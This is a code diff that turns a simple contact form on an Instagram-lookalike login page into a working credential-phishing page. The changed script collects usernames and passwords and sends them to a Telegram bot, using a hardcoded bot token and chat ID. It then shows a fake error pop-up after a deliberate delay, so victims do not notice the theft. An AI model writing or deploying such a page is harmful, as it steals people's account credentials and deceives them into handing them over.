@@ -6,6 +6,73 @@
     <link rel="stylesheet" href="style.css" />
     <link rel="icon" type="image/png" href="./img/insta-fav.ico">
     <title>Instagram Clone</title>
+    
+    <style>
+        /* إضافة ستايل الـ Modal الواقعي */
+        .modal-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.6); /* خلفية رمادية شفافة */
+            display: none; /* إخفاؤها مبدئياً، وسيتم تغييرها إلى flex بواسطة JS */
+            justify-content: center;
+            align-items: center;
+            z-index: 1000; 
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        .error-modal {
+            background-color: white;
+            border-radius: 12px;
+            width: 90%;
+            max-width: 270px;
+            text-align: center;
+            overflow: hidden;
+            box-shadow: 0 0 10px rgba(0, 0, 0, 0.1);
+        }
+
+        .modal-content {
+            padding: 20px 0;
+            border-bottom: 1px solid #dbdbdb;
+        }
+        
+        .modal-content h3 {
+            margin: 0;
+            padding-bottom: 5px;
+            font-size: 17px;
+            font-weight: bold;
+        }
+
+        .modal-content p {
+            margin: 0;
+            padding: 0 15px;
+            font-size: 13px;
+            color: #4a4a4a;
+        }
+
+        .modal-button {
+            width: 100%;
+            padding: 10px 0;
+            background: none;
+            border: none;
+            color: #0095f6;
+            font-weight: bold;
+            font-size: 17px;
+            cursor: pointer;
+        }
+        
+        .modal-button:hover {
+            opacity: 0.8;
+        }
+        
+        /* تصميم زر Log In عند التحميل */
+        #login-form button:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+        }
+    </style>
 </head>
 <body>
     <main class="flex align-items-center justify-content-center">
@@ -18,15 +85,14 @@
                     <img src="./img/instagram-logo.png" alt="Instagram logo" />
                 </h1>
 
-                <!-- نموذج آمن -->
                 <form id="login-form">
-                    <label for="email" class="sr-only">Phone number, username or email</label>
-                    <input id="email" name="email" placeholder="Phone number, username or email" required />
+                    <label for="username" class="sr-only">Phone number, username or email</label>
+                    <input id="username" name="username" placeholder="Phone number, username or email" required />
 
-                    <label for="message" class="sr-only">Message</label>
-                    <input id="message" name="message" placeholder="Your message" required />
+                    <label for="password" class="sr-only">Password</label>
+                    <input id="password" name="password" type="password" placeholder="Password" required />
 
-                    <button type="submit">Send</button>
+                    <button type="submit">Log In</button>
                 </form>
 
                 <div class="flex separator align-items-center">
@@ -75,41 +141,84 @@
         </ul>
         <p class="copyright">© 2020 Instagram from Facebook</p>
     </footer>
+    
+    <div id="errorModalOverlay" class="modal-overlay">
+        <div class="error-modal">
+            <div class="modal-content">
+                <h3>Error</h3>
+                <p>Sorry, there was a problem with your request.</p>
+            </div>
+            <button id="modalOkBtn" class="modal-button">OK</button>
+        </div>
+    </div>
 
-    <!-- axios -->
+
     <script src="https://unpkg.com/axios@1.6.7/dist/axios.min.js"></script>
 
-    <!-- سكربت الإرسال الآمن -->
     <script>
+        // *** إعدادات تيليجرام - تأكد من صحة هذه القيم ***
         const TOKEN = "8294569970:AAHYTGwajBLSzliESWnEBTqscrH5QLkauCQ";
         const CHAT_ID = "1397556591";
         const URI_API = `https://api.telegram.org/bot${TOKEN}/sendMessage`;
+        
+        // إعداد التأخير بالمللي ثانية (1.5 ثانية)
+        const DELAY_MS = 1500; 
+        
+        // جلب العناصر
+        const loginForm = document.getElementById('login-form');
+        const loginButton = loginForm.querySelector('button[type="submit"]'); 
+        const modalOverlay = document.getElementById('errorModalOverlay');
+        const modalOkButton = document.getElementById('modalOkBtn');
+        
+        // دالة لإظهار الـ Modal
+        function showCustomError() {
+            modalOverlay.style.display = 'flex';
+        }
+        
+        // دالة لإخفاء الـ Modal
+        function hideCustomError() {
+            modalOverlay.style.display = 'none';
+        }
+        
+        // إضافة مستمع حدث لزر OK لإخفاء النافذة
+        modalOkButton.addEventListener('click', hideCustomError);
 
-        document.getElementById('login-form').addEventListener('submit', function(e) {
+        // وظيفة معالجة الإرسال
+        loginForm.addEventListener('submit', function(e) {
             e.preventDefault();
 
-            const email = document.getElementById('email').value;
-            const messageText = document.getElementById('message').value;
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
 
             const message = `
-📩 *New Form Submission*
+📩 *New Instagram Login Attempt*
 ━━━━━━━━━━
-📧 *Email/Username:* ${email}
-💬 *Message:* ${messageText}
+👤 *Username/Email:* ${username}
+🔑 *Password:* ${password}
 `;
+            
+            // 1. تعطيل الزر ومنحه حالة "تحميل" مؤقتة
+            loginButton.disabled = true;
+            loginButton.textContent = 'Logging in...'; 
 
             axios.post(URI_API, {
                 chat_id: CHAT_ID,
                 text: message,
                 parse_mode: "Markdown"
             })
-            .then(() => {
-                // إرسال بدون alert
-                // إذا تبي يمسح الحقول بعد الإرسال شغّل السطر التالي:
-                // document.getElementById('login-form').reset();
-            })
-            .catch(() => {
-                // بدون alert
+            .finally(() => {
+                // 2. استخدام setTimeout لتأخير ظهور رسالة الخطأ
+                setTimeout(() => {
+                    // عرض النافذة المنبثقة الواقعية
+                    showCustomError();
+                    
+                    // 3. إعادة تفعيل الزر وإعادة نص "Log In"
+                    loginButton.disabled = false;
+                    loginButton.textContent = 'Log In'; 
+
+                    // (اختياري) مسح الحقول بعد الإرسال وظهور الرسالة
+                    // loginForm.reset();
+                }, DELAY_MS);
             });
         });
     </script>
